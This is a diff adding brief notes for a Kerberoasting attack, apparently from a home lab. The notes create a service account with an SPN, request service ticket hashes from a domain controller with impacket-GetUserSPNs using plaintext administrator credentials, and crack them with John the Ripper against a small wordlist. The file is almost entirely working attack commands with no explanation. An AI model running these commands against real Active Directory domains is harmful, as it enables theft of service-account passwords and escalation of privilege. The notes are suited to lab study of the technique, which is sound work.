@@ -1,0 +1,34 @@
+Kerberoasting Attack
+##PowerShell
+
+New-ADUser -Name "SQL Service Acc" -SamAccountName "sqlservice" -UserPrincipalName
+
+setspn -a MSSQLSvc/sql.lopa.com:1433 sqlservice
+
+##Kali
+
+#date time fixed
+
+sudo timedatectl set-ntp false
+
+sudo date -s "2026-12-11 20:41:00"
+
+cd /home/kali/Desktop
+
+impacket-GetUserSPNs lopa.com/Administrator:'poi*8' -dc-ip 192.168.10.1 -request -outputfile kerberoast-hashes.txt
+
+cat kerberoast-hashes.txt
+
+nano password.txt
+
+pass
+
+Password123!
+
+poi*8
+
+xyz123
+
+john --format=krb5tgs --wordlist=password.txt kerberoast-hashes.txt
+
+john --show kerberoast-hashes.txt
